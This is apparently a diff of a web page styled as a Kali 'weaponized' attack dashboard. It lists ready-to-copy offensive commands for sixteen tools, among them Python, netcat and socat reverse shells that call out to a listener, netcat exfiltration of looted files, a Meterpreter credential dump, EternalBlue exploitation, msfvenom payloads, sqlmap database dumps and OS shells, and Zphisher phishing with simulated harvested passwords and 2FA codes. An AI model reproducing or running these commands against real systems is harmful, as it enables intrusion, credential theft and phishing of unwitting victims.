-              <span class="prompt-prefix">┌──(kali㉿darkxcyberxz)-[~]<br>└─$</span>
-              <input type="text" id="cliCommandInput" class="term-input" placeholder="Type command or choose from cheatsheet below..." onkeydown="handleInputKey(event)">
+                <input type="text" id="cmdInput" class="cmd-input" placeholder="Type command or query tool (e.g., 'run exploit', 'help')...">
+                <button class="exec-btn" onclick="executeManualCommand()">EXECUTE</button>
             </div>
-          </div>
-        </div>
+        </main>
 
-        <!-- SECTION 2: STEP-BY-STEP LINUX EXECUTION & MENU WORKFLOW -->
-        <div>
-          <div class="hud-section-header">
-            <div class="hud-section-title">LINUX WORKFLOW &amp; INTERACTIVE MENU GUIDE</div>
-            <div class="hud-section-tag">STEP-BY-STEP EXECUTION</div>
-          </div>
-          <div class="workflow-timeline" id="workflowTimeline">
-            <!-- Dynamically injected step-by-step guides -->
-          </div>
-        </div>
+    </div>
 
-        <!-- SECTION 3: WEAPONIZED COMMAND CHEATSHEET -->
-        <div>
-          <div class="hud-section-header">
-            <div class="hud-section-title">PRODUCTION SYNTAX &amp; OPERATIONAL FLAGS</div>
-            <div class="hud-section-tag">READY TO COPY</div>
-          </div>
-          <div class="command-grid" id="commandGrid">
-            <!-- Dynamically injected commands -->
-          </div>
-        </div>
+    <!-- FOOTER STATUS -->
+    <footer class="footer-status">
+        <div>CORE: <span>ONLINE</span> &nbsp;|&nbsp; ARSENAL: <span id="toolCount">16 MODULES</span> &nbsp;|&nbsp; SANDBOX: <span>KALI-ROLLING</span></div>
+        <div>NODE: <span>DX08-KALI</span> &nbsp;|&nbsp; LATENCY: <span>14ms</span></div>
+    </footer>
 
-      </div>
+    <!-- LOGIC & SCRIPTS -->
+    <script>
+        // 16 TOOLS COMPLETE ARSENAL DATABASE
+        const arsenal = [
+            {
+                id: 0,
+                code: "AI",
+                color: "#00f2ff",
+                category: "AUTONOMOUS INTELLIGENCE HUB",
+                isRed: false,
+                name: "00. DX08 Neural AI Knowledge Core",
+                setup: `# Initializing DX08 Neural Enterprise Engine...\nexport DX08_ENV=PRODUCTION\ncurl -s https://api.darkcyber.local/v1/weights -o ./weights.bin\npython3 -m dx08.core --bind 127.0.0.1:8080 --model neural-v160`,
+                exploit: `# Querying AI Neural Matrix for zero-day attack vectors\npython3 dx08_query.py --target "enterprise-target.local" --scan deep --generate-payloads\n[+] Neural attack graph mapped.\n[+] Recommended Vector: CVE-2024-ExploitChain`,
+                impact: `# Automating Post-Compromise persistence\n./dx08_ai --agent-deploy --stealth-level 5 --exfil-tokens\n[STATUS] Neural Autonomous agent active on internal domain controller.`
+            },
+            {
+                id: 1,
+                code: "MSF",
+                color: "#ff2a51",
+                category: "[RED-TEAM ATTACK MATRIX]",
+                isRed: true,
+                name: "01. Metasploit C2 & Attack Analysis",
+                setup: `# Launching Metasploit Framework Console\nmsfdb init && msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp`,
+                exploit: `# Configure listener parameters\nset LHOST 0.0.0.0\nset LPORT 4444\nset ExitOnSession false\nexploit -j -z`,
+                impact: `# Interacting with active Meterpreter shell\nsessions -i 1\nmeterpreter > sysinfo\nmeterpreter > load kiwi\nmeterpreter > creds_all\nmeterpreter > hashdump`
+            },
+            {
+                id: 2,
+                code: "SQL",
+                color: "#ff9100",
+                category: "EXPLOITATION & DATABASE TAKEOVER",
+                isRed: false,
+                name: "02. Sqlmap DB Takeover Guide",
+                setup: `# Target URL injection testing\nsqlmap -u "https://target.local/item.php?id=1" --batch --banner`,
+                exploit: `# Dumping current user and database schema\nsqlmap -u "https://target.local/item.php?id=1" --dbs --current-user --is-dba`,
+                impact: `# Spawning interactive OS shell via SQL Injection\nsqlmap -u "https://target.local/item.php?id=1" --os-shell --priv-esc`
+            },
+            {
+                id: 3,
+                code: "ZPH",
+                color: "#d000ff",
+                category: "CREDENTIAL HARVESTING & PHISHING",
+                isRed: false,
+                name: "03. Zphisher Social Engineering",
+                setup: `# Cloning and launching Zphisher Tunnel Matrix\ngit clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher && bash zphisher.sh`,
+                exploit: `# Select template [01] Multi-OAuth Portal\n# Forwarding via Cloudflared Tunnel Protocol\n[+] Web Portal URL: https://auth-verify-security.trycloudflare.com`,
+                impact: `# Monitoring Real-time Credentials Capture\n[+] VICTIM IP   : 192.168.1.104\n[+] USERNAME    : admin@target.com\n[+] PASSWORD    : P@ssw0rd2026!`
+            },
+            {
+                id: 4,
+                code: "HYD",
+                color: "#ffea00",
+                category: "CREDENTIAL HARVESTING & PHISHING",
+                isRed: false,
+                name: "04. THC Hydra Bruteforce Matrix",
+                setup: `# Preparing target wordlists\nwordlists: /usr/share/wordlists/rockyou.txt\nusers: /tmp/target_users.txt`,
+                exploit: `# Launching Multi-Threaded SSH Bruteforce\nhydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -V -f`,
+                impact: `# Extracting successful access combinations\n[22][ssh] host: 10.10.10.25 login: root password: toor\nssh root@10.10.10.25 -p 22`
+            },
+            {
+                id: 5,
+                code: "JOHN",
+                color: "#00f2ff",
+                category: "HASH CRACKING DIVISION",
+                isRed: false,
+                name: "05. John the Ripper Hash Guide",
+                setup: `# Parsing /etc/shadow or NTLM dump\nunshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt`,
+                exploit: `# Cracking hashes using customized wordlist and rules\njohn --wordlist=/usr/share/wordlists/rockyou.txt --rules /tmp/unshadowed.txt`,
+                impact: `# View cracked plaintext passwords\njohn --show /tmp/unshadowed.txt\n[+] 4 Password hashes recovered successfully.`
+            },
+            {
+                id: 6,
+                code: "HASH",
+                color: "#ff5252",
+                category: "HASH CRACKING DIVISION",
+                isRed: false,
+                name: "06. Hashcat GPU Performance",
+                setup: `# Identify Hash Mode (1000 = NTLM, 0 = MD5, 1800 = sha512crypt)\nhashcat -I`,
+                exploit: `# High-Speed GPU Crack Mode (NTLM)\nhashcat -m 1000 -a 0 hashes.ntlm /usr/share/wordlists/rockyou.txt -O -w 3`,
+                impact: `# Output cracked plaintexts\nhashcat -m 1000 --show hashes.ntlm`
+            },
+            {
+                id: 7,
+                code: "PY",
+                color: "#00ff66",
+                category: "PERSISTENCE & LATERAL MOVEMENT",
+                isRed: false,
+                name: "07. Python Reverse Shell Evasion",
+                setup: `# Prepare obfuscated payload\nexport RHOST="10.10.14.2"; export RPORT=9001`,
+                exploit: `# One-Liner Execution via Target Shell\npython3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${RHOST}",${RPORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/bash")'`,
+                impact: `# Stabilizing TTY\npython3 -c 'import pty; pty.spawn("/bin/bash")'\nexport TERM=xterm`
+            },
+            {
+                id: 8,
+                code: "NC",
+                color: "#3d8bff",
+                category: "PERSISTENCE & LATERAL MOVEMENT",
+                isRed: false,
+                name: "08. Netcat Listener Tactics",
+                setup: `# Start encrypted or raw listener on Kali\nnc -nlvp 9001`,
+                exploit: `# Connect from Linux target with FIFO pipe\nrm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.2 9001 >/tmp/f`,
+                impact: `# Transferring files across the socket\n# On Listener: nc -lvp 4445 > loot.tar.gz\n# On Target  : nc 10.10.14.2 4445 < loot.tar.gz`
+            },
+            {
+                id: 9,
+                code: "SOC",
+                color: "#b026ff",
+                category: "PERSISTENCE & LATERAL MOVEMENT",
+                isRed: false,
+                name: "09. Socat Encrypted Tunneling",
+                setup: `# Generate self-signed SSL/TLS certificate\nopenssl req -newkey rsa:2048 -nodes -keyout socat.key -x509 -days 365 -out socat.crt\ncat socat.key socat.crt > socat.pem`,
+                exploit: `# Start Fully Encrypted Listener (Bypasses IDS/IPS)\nsocat OPENSSL-LISTEN:443,cert=socat.pem,verify=0 FILE:\`tty\`,raw,echo=0`,
+                impact: `# Reverse encrypted connection from client\nsocat OPENSSL:10.10.14.2:443,verify=0 EXEC:"/bin/bash",pty,stderr,setsid,sigint,sane`
+            },
+            {
+                id: 10,
+                code: "NMAP",
+                color: "#00f2ff",
+                category: "NETWORK RECONNAISSANCE",
+                isRed: false,
+                name: "10. Nmap Stealth Recon Engine",
+                setup: `# Fast SYN Stealth scan with vulnerability scripts\nnmap -sS -p- --min-rate 5000 -T4 10.10.10.50 -oA nmap_fast`,
+                exploit: `# Service Version + Default Vulnerability Scripts\nnmap -sC -sV -p 21,22,80,443,445 10.10.10.50 --script=vuln -oN detailed_vulns.txt`,
+                impact: `# Firewall Evasion Scan\nnmap -f -D RND:5 -g 53 10.10.10.50`
+            },
+            {
+                id: 11,
+                code: "BURP",
+                color: "#ff8400",
+                category: "WEB APPLICATION TESTING",
+                isRed: false,
+                name: "11. Burp Suite Professional Flow",
+                setup: `# Export Kali CA Certificate & Proxy Listener configuration\ncurl -x http://127.0.0.1:8080 http://burp/cert -o /usr/local/share/ca-certificates/burp.crt\nupdate-ca-certificates`,
+                exploit: `# Send target request to Burp Intruder & Turbo Intruder\n# Automating JWT Token Manipulation & Race Conditions`,
+                impact: `# CSRF PoC Generation & Response Alteration\n# Bypassing 2FA with HTTP Header Tampering`
+            },
+            {
+                id: 12,
+                code: "GOB",
+                color: "#aaff00",
+                category: "WEB APPLICATION TESTING",
+                isRed: false,
+                name: "12. Gobuster Directory Enumeration",
+                setup: `# Fetch Directory Wordlists\nexport WORDLIST=/usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt`,
+                exploit: `# Recursive Directory & File Extension Fuzzing\ngobuster dir -u https://target.local -w $WORDLIST -x php,html,txt,bak,json -t 40 -k`,
+                impact: `# Subdomain Enumeration via DNS\ngobuster dns -d target.local -w /usr/share/wordlists/subdomains-top1mil-5000.txt`
+            },
+            {
+                id: 13,
+                code: "WIRE",
+                color: "#38b6ff",
+                category: "PACKET CAPTURE & FORENSICS",
+                isRed: false,
+                name: "13. Wireshark Network Forensics",
+                setup: `# Start headless capture on interface eth0\ntshark -i eth0 -w /tmp/capture.pcap -f "tcp port 80 or tcp port 443"`,
+                exploit: `# Filter Plaintext HTTP Credentials & NTLM Auth\ntshark -r /tmp/capture.pcap -Y "http.request.method == POST" -T fields -e http.file_data`,
+                impact: `# Extracting Transferred Files from Capture\ntshark -r /tmp/capture.pcap --export-objects "http,/tmp/loot"`
+            },
+            {
+                id: 14,
+                code: "NIK",
+                color: "#c77dff",
+                category: "WEB APPLICATION TESTING",
+                isRed: false,
+                name: "14. Nikto Web Vulnerability Scanner",
+                setup: `# Update Nikto vulnerability database plugins\nnikto -update`,
+                exploit: `# Run Comprehensive Web Scan\nnikto -h https://target.local -Tuning 123bde -output /tmp/nikto_report.html`,
+                impact: `# Bypassing WAF with IDS Evasion switches\nnikto -h https://target.local -evasion 1`
+            },
+            {
+                id: 15,
+                code: "PEAS",
+                color: "#ff3b81",
+                category: "PRIVILEGE ESCALATION",
+                isRed: false,
+                name: "15. LinPEAS Privilege Escalator",
+                setup: `# Download LinPEAS script directly in memory\ncurl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh`,
+                exploit: `# Searching SUID / Sudo Misconfigurations & CVE vectors\n./linpeas.sh -a -q > /tmp/linpeas_out.txt`,
+                impact: `# Exploiting Highlighted Vulnerable Vector (99% PE)\nsudo -u#-1 /bin/bash\n[root@target]# id -> uid=0(root) gid=0(root)`
+            }
+        ];
 
-      <!-- Bottom Telemetry Bar -->
-      <footer class="telemetry-footer">
-        <div class="telemetry-items">
-          <div>CORE: <span class="telemetry-val">ONLINE</span></div>
-          <div>ACTIVE ARSENAL: <span class="telemetry-val">16 MODULES</span></div>
-          <div>SANDBOX: <span class="telemetry-val">KALI-ROLLING</span></div>
-          <div>SHELL: <span class="telemetry-val">/bin/zsh</span></div>
-        </div>
-        <div>LATENCY: <span class="telemetry-val">14ms</span> // NODE: DX08-KALI</div>
-      </footer>
+        let selectedToolId = 0;
+        let currentPhase = 'setup';
 
-    </section>
+        // RENDER TOOLS IN SIDEBAR
+        function renderTools(filterText = '') {
+            const container = document.getElementById('toolListContainer');
+            container.innerHTML = '';
 
-  </main>
+            let lastCategory = '';
 
-  <script>
-    // Audio Feedback for Tactical Experience
-    let audioCtx = null;
-    function playBeep(freq = 880, duration = 0.05) {
-      try {
-        if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-        if (audioCtx.state === 'suspended') audioCtx.resume();
-        const osc = audioCtx.createOscillator();
-        const gain = audioCtx.createGain();
-        osc.type = 'sawtooth';
-        osc.frequency.setValueAtTime(freq, audioCtx.currentTime);
-        gain.gain.setValueAtTime(0.02, audioCtx.currentTime);
-        gain.gain.exponentialRampToValueAtTime(0.0001, audioCtx.currentTime + duration);
-        osc.connect(gain);
-        gain.connect(audioCtx.destination);
-        osc.start();
-        osc.stop(audioCtx.currentTime + duration);
-      } catch (e) {}
-    }
+            const filtered = arsenal.filter(t => 
+                t.name.toLowerCase().includes(filterText.toLowerCase()) || 
+                t.code.toLowerCase().includes(filterText.toLowerCase()) ||
+                t.category.toLowerCase().includes(filterText.toLowerCase())
+            );
 
-    // Comprehensive Database of 16 Tools with Real Linux Banners, Steps & Menus
-    const TOOLS_DB = [
-      {
-        id: 'zphisher',
-        name: 'ZPHISHER ADVERSARY SUITE',
-        category: 'ADVERSARY',
-        badge: 'LAB // 01',
-        desc: 'Spear-phishing simulation framework with over 30 dynamic OTP authentication portals, Cloudflared tunnels, and session forwarding.',
-        defaultCmd: 'bash zphisher.sh',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & DEPENDENCIES',
-            desc: 'Clone the official GitHub repository and ensure curl, php, git and openssh packages are available.',
-            code: 'sudo apt update && sudo apt install git php curl openssh-client -y\ngit clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher && chmod +x zphisher.sh'
-          },
-          {
-            stepNum: '02',
-            title: 'LAUNCH TOOL & SELECT ATTACK VECTOR MENU',
-            desc: 'Start the script with bash. Linux terminal will display the 32-option interactive menu. Enter the vector number (e.g. 03 for Microsoft, 01 for Google).',
-            code: 'bash zphisher.sh\n[>] Select an option [1-32]: 03  (Microsoft 365)\n[>] Choose Page Template: 01   (Standard Login Page)'
-          },
-          {
-            stepNum: '03',
-            title: 'CONFIGURE REVERSE PROXY TUNNEL',
-            desc: 'Select your preferred public port forwarding service. Cloudflared option 01 creates a high-reputation free HTTPS link instantly.',
-            code: '[>] Choose Port Forwarding Service:\n    [01] Cloudflared (Recommended - High Uptime)\n    [02] LocalXpose\n    [03] Ngrok\n[>] Option: 01'
-          },
-          {
-            stepNum: '04',
-            title: 'LIVE CREDENTIAL CAPTURE & ARTIFACT AUDITING',
-            desc: 'Once the victim connects, real-time victim telemetry (User-Agent, IP, Password, and 2FA OTP) is displayed and logged to disk.',
-            code: '[+] Captured credentials saved to: .server/www/usernames.txt\n[+] Captured IP and Geolocation logged to: .server/www/ip.txt'
-          }
-        ],
-        commands: [
-          {
-            title: 'Interactive Full Terminal Menu',
-            syntax: 'bash zphisher.sh',
-            desc: 'Opens the full Kali terminal interactive menu for selecting attack templates and tunneling services.'
-          },
-          {
-            title: 'Automated Cloudflared Silent Run',
-            syntax: 'bash zphisher.sh -t 1 -o cloudflared -p 8080',
-            desc: 'Bypasses interactive prompts and immediately spins up an encrypted reverse tunnel on port 8080.'
-          },
-          {
-            title: 'Real-Time Log Stream Monitor',
-            syntax: 'tail -f .server/www/usernames.txt',
-            desc: 'Monitors incoming harvested usernames, passwords, and 2FA OTP codes in real time.'
-          }
-        ],
-        simOutput: [
-          { type: 'banner', text: ' _____ _____ _____ _____ _____ _____ _____ _____\n|__   |  _  |  |  |     |   __|  |  |   __| __  |\n|   __|   __|     |-   -|__   |     |   __|    -|\n|_____|__|  |__|__|_____|_____|__|__|_____|__|__|' },
-          { type: 'menu', text: ':: SELECT AN ATTACK VECTOR ::\n [01] Google       [09] Netflix      [17] Steam       [25] ProtonMail\n [02] Facebook     [10] PayPal       [18] Twitter     [26] Spotify\n [03] Microsoft    [11] GitHub       [19] Discord     [27] Adobe ID\n [04] Instagram    [12] LinkedIn     [20] Snapchat    [28] Custom' },
-          { type: 'cmd', text: '[>] Select an option [1-32]: 03' },
-          { type: 'dim', text: '[+] Selected Attack Vector: Microsoft 365 Enterprise Portal' },
-          { type: 'dim', text: '[>] Choose Tunneling: [01] Cloudflared  [02] LocalXpose  [03] Ngrok: 01' },
-          { type: 'warn', text: '[*] Starting PHP Server on 127.0.0.1:8080...' },
-          { type: 'warn', text: '[*] Initializing Cloudflared Tunneling Engine...' },
-          { type: 'success', text: '[+] Public URL: https://identity-portal-auth.trycloudflare.com' },
-          { type: 'dim', text: '[*] Waiting for incoming client handshake on port 8080...' },
-          { type: 'warn', text: '[!] [TARGET CONNECTED] IP: 198.51.100.44 | Windows 11 Enterprise (Chrome 124)' },
-          { type: 'success', text: '[!] [CREDENTIAL HARVESTED] User: admin@darkxcyberxz.com | Pass: P@ssw0rd2025!' },
-          { type: 'success', text: '[!] [2FA TOTP TOKEN] 820194 (Written to .server/www/usernames.txt)' }
-        ]
-      },
-      {
-        id: 'nmap',
-        name: 'NMAP NETWORK ENGINE',
-        category: 'RECON',
-        badge: 'LAB // 02',
-        desc: 'Industry standard network mapper, OS fingerprinting engine, and NSE vulnerability scanner.',
-        defaultCmd: 'nmap -sV -sC -O -T4 10.10.10.50',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & VERIFICATION',
-            desc: 'Pre-installed on Kali Linux. For Ubuntu/Debian or Arch Linux systems, install directly from official repositories.',
-            code: 'sudo apt update && sudo apt install nmap -y\nnmap --version'
-          },
-          {
-            stepNum: '02',
-            title: 'HOST DISCOVERY & PING SWEEP',
-            desc: 'Identify active hosts on the subnet without sending full port probes using fast ARP or ICMP ping sweeps.',
-            code: 'nmap -sn 10.10.10.0/24'
-          },
-          {
-            stepNum: '03',
-            title: 'SERVICE VERSION & NSE SCRIPT PROBE',
-            desc: 'Scan all TCP ports with service banner fingerprinting (-sV) and default NSE safety scripts (-sC).',
-            code: 'nmap -p- -sV -sC -O -T4 10.10.10.50 -oN target_scan.txt'
-          },
-          {
-            stepNum: '04',
-            title: 'ANALYZING OUTPUT & NSE REPORTS',
-            desc: 'Review open ports, services, vulnerable CVEs, and OS detection saved directly in target_scan.txt.',
-            code: 'cat target_scan.txt | grep "open"'
-          }
-        ],
-        commands: [
-          {
-            title: 'Full TCP Port Scan with Scripts',
-            syntax: 'nmap -p- -sV -sC -T4 -Pn 10.10.10.50',
-            desc: 'Probes all 65,535 TCP ports without ping check (-Pn), checks service versions, and runs default NSE scripts.'
-          },
-          {
-            title: 'Fast Stealth SYN Scan',
-            syntax: 'nmap -sS --top-ports 1000 --min-rate 2500 -T4 10.10.10.50',
-            desc: 'Sends half-open raw TCP SYN packets to discover active ports without completing the 3-way handshake.'
-          },
-          {
-            title: 'Vulnerability Script Engine (NSE)',
-            syntax: 'nmap --script=vuln -sV -p 80,443,445 10.10.10.50',
-            desc: 'Runs known CVE vulnerability audits against exposed HTTP, HTTPS, and SMB endpoints.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Starting Nmap 7.94 ( https://nmap.org ) at 2025-05-10 03:14 EDT' },
-          { type: 'dim', text: 'Initiating SYN Stealth Scan against 10.10.10.50 [1000 ports]' },
-          { type: 'dim', text: 'Discovered open port 21/tcp on 10.10.10.50' },
-          { type: 'dim', text: 'Discovered open port 22/tcp on 10.10.10.50' },
-          { type: 'dim', text: 'Discovered open port 80/tcp on 10.10.10.50' },
-          { type: 'dim', text: 'Discovered open port 443/tcp on 10.10.10.50' },
-          { type: 'dim', text: 'Initiating Service scan against 4 open ports...' },
-          { type: 'success', text: 'PORT     STATE SERVICE     VERSION\n21/tcp   open  ftp         vsftpd 3.0.3 (Anonymous login allowed)\n22/tcp   open  ssh         OpenSSH 8.9p1 Ubuntu (Ubuntu Linux)\n80/tcp   open  http        Apache httpd 2.4.52 ((Ubuntu))\n443/tcp  open  ssl/http    Apache httpd 2.4.52' },
-          { type: 'dim', text: 'Device type: general purpose | Running: Linux 5.X' },
-          { type: 'success', text: 'Nmap done: 1 IP address (1 host up) scanned in 4.18 seconds' }
-        ]
-      },
-      {
-        id: 'metasploit',
-        name: 'METASPLOIT FRAMEWORK',
-        category: 'EXPLOIT',
-        badge: 'LAB // 03',
-        desc: 'Advanced penetration testing and exploit execution platform featuring msfconsole, payload generation, and Meterpreter C2.',
-        defaultCmd: 'msfconsole -q',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INITIALIZE POSTGRES DATABASE & MSFCONSOLE',
-            desc: 'On Kali Linux, initialize the backend database cache to accelerate exploit searching and module loading.',
-            code: 'sudo msfdb init\nmsfconsole -q'
-          },
-          {
-            stepNum: '02',
-            title: 'SEARCH AND SELECT EXPLOIT MODULE',
-            desc: 'Query the exploit database for target vulnerabilities and load the desired exploit module.',
-            code: 'msf6 > search type:exploit name:eternalblue\nmsf6 > use exploit/windows/smb/ms17_010_eternalblue'
-          },
-          {
-            stepNum: '03',
-            title: 'CONFIGURE TARGET & PAYLOAD OPTIONS',
-            desc: 'Set the remote target IP (RHOSTS), your local listener IP (LHOST), and choose a reverse TCP meterpreter stager.',
-            code: 'msf6 exploit(ms17_010_eternalblue) > set RHOSTS 10.10.10.50\nmsf6 exploit(ms17_010_eternalblue) > set LHOST 10.10.14.2\nmsf6 exploit(ms17_010_eternalblue) > set PAYLOAD windows/x64/meterpreter/reverse_tcp'
-          },
-          {
-            stepNum: '04',
-            title: 'TRIGGER EXPLOIT & INTERACT WITH SESSION',
-            desc: 'Execute the attack payload. Once successful, an interactive Meterpreter shell drops into system memory.',
-            code: 'msf6 exploit(ms17_010_eternalblue) > exploit\nmeterpreter > getuid\nmeterpreter > sysinfo'
-          }
-        ],
-        commands: [
-          {
-            title: 'Interactive Multi-Handler Listener',
-            syntax: 'msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 10.10.14.2; set LPORT 4444; run"',
-            desc: 'Spawns a silent multi-session reverse TCP listener waiting for incoming C2 callbacks.'
-          },
-          {
-            title: 'Generate Encoded Msfvenom Payload',
-            syntax: 'msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.2 LPORT=9001 -f elf -o reverse.elf',
-            desc: 'Compiles a standalone Linux 64-bit ELF reverse shell configured with custom IP and Port.'
-          }
-        ],
-        simOutput: [
-          { type: 'banner', text: '       =[ metasploit v6.3.55-dev                          ]\n+ -- --=[ 2388 exploits - 1234 auxiliary - 418 post       ]\n+ -- --=[ 1391 payloads - 46 encoders - 11 nops           ]' },
-          { type: 'cmd', text: 'msf6 > use exploit/multi/handler' },
-          { type: 'dim', text: 'msf6 exploit(multi/handler) > set PAYLOAD windows/x64/meterpreter/reverse_tcp' },
-          { type: 'dim', text: 'msf6 exploit(multi/handler) > set LHOST 10.10.14.2' },
-          { type: 'dim', text: 'msf6 exploit(multi/handler) > set LPORT 4444' },
-          { type: 'warn', text: '[*] Started reverse TCP handler on 10.10.14.2:4444' },
-          { type: 'dim', text: '[*] Sending stage (201798 bytes) to 10.10.10.50' },
-          { type: 'success', text: '[*] Meterpreter session 1 opened (10.10.14.2:4444 -> 10.10.10.50:49210)' },
-          { type: 'cmd', text: 'meterpreter > sysinfo' },
-          { type: 'dim', text: 'Computer        : WORKSTATION-SEC\nOS              : Windows 10 (10.0 Build 19045).\nArchitecture    : x64\nMeterpreter     : x64/windows' },
-          { type: 'cmd', text: 'meterpreter > getuid' },
-          { type: 'success', text: 'Server username : NT AUTHORITY\\SYSTEM' }
-        ]
-      },
-      {
-        id: 'sqlmap',
-        name: 'SQLMAP DATABASE INJECTOR',
-        category: 'EXPLOIT',
-        badge: 'LAB // 04',
-        desc: 'Automated SQL injection detection and database takeover tool supporting error-based, UNION query, and blind SQLi engines.',
-        defaultCmd: 'sqlmap -u "https://target.dx08.com/view?id=1" --batch --dbs',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & DEPENDENCIES',
-            desc: 'Pre-installed on Kali Linux. Requires Python 3 on standalone Linux or macOS.',
-            code: 'sudo apt update && sudo apt install sqlmap -y'
-          },
-          {
-            stepNum: '02',
-            title: 'PARAMETER TEST & DBMS FINGERPRINT',
-            desc: 'Point sqlmap at the target URL. The engine identifies injectable parameters and prints interactive DBMS prompts.',
-            code: 'sqlmap -u "http://target.dx08.com/products.php?id=1" --dbs --batch'
-          },
-          {
-            stepNum: '03',
-            title: 'ENUMERATE TABLES & SENSITIVE COLUMNS',
-            desc: 'Once database names are dumped, select the schema to view tables and column definitions.',
-            code: 'sqlmap -u "http://target.dx08.com/products.php?id=1" -D production_db --tables'
-          },
-          {
-            stepNum: '04',
-            title: 'DUMP RECORDS & SPAWN OS SHELL',
-            desc: 'Dump user credentials or attempt administrative OS shell execution via xp_cmdshell / UDF.',
-            code: 'sqlmap -u "http://target.dx08.com/products.php?id=1" -D production_db -T users --dump'
-          }
-        ],
-        commands: [
-          {
-            title: 'Automated Batch Database Enumeration',
-            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" --dbs --batch',
-            desc: 'Tests parameters, skips non-critical prompts automatically, and dumps all available databases.'
-          },
-          {
-            title: 'Extract Database Table Records',
-            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" -D production_db --dump',
-            desc: 'Dumps all rows and columns from the specified production database schema.'
-          },
-          {
-            title: 'Spawn Interactive Operating System Shell',
-            syntax: 'sqlmap -u "https://target.dx08.com/view.php?id=10" --os-shell --random-agent',
-            desc: 'Attempts to gain remote command execution through database stored procedures.'
-          }
-        ],
-        simOutput: [
-          { type: 'banner', text: '        ___ \n       __H__\n ___ ___[,]_____ ___ ___  {1.8.4#stable}\n|_ -| . [']     | .\'| . |\n|___|_  ["]_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org' },
-          { type: 'dim', text: '[03:14:20] [INFO] testing connection to the target URL' },
-          { type: 'dim', text: '[03:14:21] [INFO] checking if the target is protected by some WAF/IPS' },
-          { type: 'warn', text: '[03:14:22] [INFO] heuristic test shows GET parameter \'id\' might be injectable' },
-          { type: 'success', text: '[03:14:23] [INFO] GET parameter \'id\' is vulnerable to UNION query injection' },
-          { type: 'dim', text: 'back-end DBMS: MySQL >= 8.0.28' },
-          { type: 'success', text: 'available databases [3]:\n[*] information_schema\n[*] production_db (users: 14,209 rows)\n[*] sys_vault' }
-        ]
-      },
-      {
-        id: 'john',
-        name: 'JOHN THE RIPPER',
-        category: 'CRACKING',
-        badge: 'LAB // 05',
-        desc: 'Fast offline password auditing suite supporting multi-format hash detection, Mangling Rules, and dictionary attacks.',
-        defaultCmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALLATION & UNPACKING ROCKYOU',
-            desc: 'Kali Linux includes John the Ripper and the rockyou.txt wordlist (compressed by default).',
-            code: 'sudo apt install john john-data -y\nsudo gzip -d /usr/share/wordlists/rockyou.txt.gz'
-          },
-          {
-            stepNum: '02',
-            title: 'HASH IDENTIFICATION & LOAD',
-            desc: 'Save your target hashes into a text file. John automatically detects SHA-512, MD5, NTLM, and Bcrypt.',
-            code: 'nano hashes.txt\njohn hashes.txt'
-          },
-          {
-            stepNum: '03',
-            title: 'EXECUTE DICTIONARY CRACK WITH RULES',
-            desc: 'Run dictionary mode with word mangling rules to test leetspeak substitutions and suffix additions.',
-            code: 'john --wordlist=/usr/share/wordlists/rockyou.txt --rules=Jumbo hashes.txt'
-          },
-          {
-            stepNum: '04',
-            title: 'VIEW CRACKED PASSWORDS',
-            desc: 'Display all cracked plaintext passwords stored in the permanent john.pot database.',
-            code: 'john --show hashes.txt'
-          }
-        ],
-        commands: [
-          {
-            title: 'Dictionary Attack with RockYou',
-            syntax: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt',
-            desc: 'Cracks exported shadow or NT hashes against common dictionary lists.'
-          },
-          {
-            title: 'Jumbo Rule-Based Mangling',
-            syntax: 'john --wordlist=rockyou.txt --rules=Jumbo hashes.txt',
-            desc: 'Applies leetspeak mutations, capitalization, and permutations to wordlist entries.'
-          },
-          {
-            title: 'Display Cracked Credentials',
-            syntax: 'john --show --format=NT hashes.txt',
-            desc: 'Reads john.pot and outputs all cracked plaintext password pairs.'
-          }
-        ],
-        simOutput: [
-          { type: 'dim', text: 'Loaded 3 password hashes with 3 different salts (crypt, [Blowfish 32/64])' },
-          { type: 'dim', text: 'Will run 8 OpenMP threads' },
-          { type: 'dim', text: 'Proceeding with dictionary attack using rockyou.txt...' },
-          { type: 'success', text: 'albatross        (sysadmin)' },
-          { type: 'success', text: 'shadow123        (developer01)' },
-          { type: 'success', text: 'P@ssword         (guest)' },
-          { type: 'dim', text: '3g 0:00:00:02 DONE 1.54g/s 45200p/s shadow123..albatross' },
-          { type: 'warn', text: 'Use "john --show hashes.txt" to view cracked passwords' }
-        ]
-      },
-      {
-        id: 'hashcat',
-        name: 'HASHCAT GPU ACCELERATOR',
-        category: 'CRACKING',
-        badge: 'LAB // 06',
-        desc: 'Advanced GPU-accelerated hash recovery platform utilizing CUDA and OpenCL pipelines.',
-        defaultCmd: 'hashcat -m 1000 -a 0 ntlm_hashes.txt rockyou.txt',
-        steps: [
-          {
-            stepNum: '01',
-            title: 'INSTALL GPU DRIVERS & HASHCAT',
-            desc: 'Install Hashcat and verify your GPU acceleration devices with benchmark mode.',
-            code: 'sudo apt update && sudo apt install hashcat -y\nhashcat -I'
-          },
